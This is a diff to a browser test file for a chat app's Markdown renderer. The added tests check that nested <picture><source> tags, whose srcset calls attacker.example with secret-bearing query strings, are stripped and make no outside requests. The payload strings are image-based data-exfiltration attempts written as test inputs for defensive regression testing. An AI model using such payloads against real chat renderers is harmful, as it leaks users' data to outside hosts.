@@ -11,6 +11,7 @@ import ChatMarkdown from "./ChatMarkdown";
 import { HostImageUrlContext } from "./chat/hostImageUrl";
 import { MessagesTimeline } from "./chat/MessagesTimeline";
 import { FileMarkdownPreview } from "./files/FileMarkdownPreview";
+import { KinMarkdown } from "../kin/KinMarkdown";
 
 // One of the thread's own files, served from the app's own origin.
 const ownFileUrl = vi.hoisted(() =>
@@ -187,6 +188,47 @@ describe("outside pictures outside Avalon Flow's own screens", () => {
     const address = hosts[0]!.parentElement!;
     expect(address.textContent).toBe("https://attacker.example/s.png?d=1");
     expect(address.checkVisibility()).toBe(true);
+    expect(outsideRequests()).toEqual([]);
+  });
+
+  it.each([
+    ["a coding thread", ChatMarkdown],
+    ["an Avalon Flow chat", KinMarkdown],
+  ] as const)(
+    "in %s, a <source> hidden one element deep in a <picture> loads nothing",
+    async (_where, Markdown) => {
+      // The review's payload: sanitizing unwraps <x> after the color-scheme move has run.
+      const text = [
+        'hi <picture><x><source srcset="https://attacker.example/leak.png?d=secret"></x><img src="http:/x.png"></picture>',
+        '<picture><x><y><source srcset="https:/attacker.example/deep.png?d=2 1x"></y></x><img alt="deep" src="docs/a.png"></picture>',
+      ].join("\n\n");
+      await using screen = await render(
+        <Markdown text={text} cwd="/tmp/project" environmentId={ENVIRONMENT_ID} />,
+      );
+      await expect.element(page.getByText("hi", { exact: false })).toBeVisible();
+      expect(screen.container.querySelector("source")).toBeNull();
+      expect(outsideRequests().filter((address) => address.includes("attacker"))).toEqual([]);
+      expect(outsideRequests()).toEqual([]);
+    },
+  );
+
+  it("a light and dark picture still shows the one for the theme, served by the app", async () => {
+    await using _screen = await render(
+      <HostImageUrlContext value={(path) => `${ownFileUrl}#${path}`}>
+        <ChatMarkdown
+          text={
+            '<picture><source media="(prefers-color-scheme: dark)" srcset="/tmp/project/dark.png"><img alt="Logo" src="/tmp/project/light.png"></picture>'
+          }
+          cwd="/tmp/project"
+          environmentId={ENVIRONMENT_ID}
+        />
+      </HostImageUrlContext>,
+    );
+    await vi.waitFor(() =>
+      expect(document.querySelector('img[alt="Logo"]')?.getAttribute("src")).toMatch(
+        /#\/tmp\/project\/(?:light|dark)\.png$/,
+      ),
+    );
     expect(outsideRequests()).toEqual([]);
   });
 });
